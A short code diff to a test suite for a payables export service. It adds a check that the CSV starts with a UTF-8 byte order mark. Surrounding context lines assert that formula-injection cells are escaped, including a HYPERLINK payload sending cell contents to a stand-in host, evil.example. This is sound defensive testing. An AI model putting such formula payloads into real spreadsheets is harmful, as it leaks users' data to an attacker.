@@ -46,6 +46,8 @@ describe('PayablesExportService', () => {
     expect(csv).toContain(`"'=HYPERLINK(""http://evil.example/?""&A1,""x"")"`);
     expect(csv).toContain("'@SUM(1+1)");
     expect(csv).not.toMatch(/(^|,)"?=HYPERLINK/m);
+    // Opens with the UTF-8 BOM, so Excel reads non-Latin names right.
+    expect(csv.startsWith('\uFEFF')).toBe(true);
   });
 
   it('neutralises the same cells in XLSX', async () => {
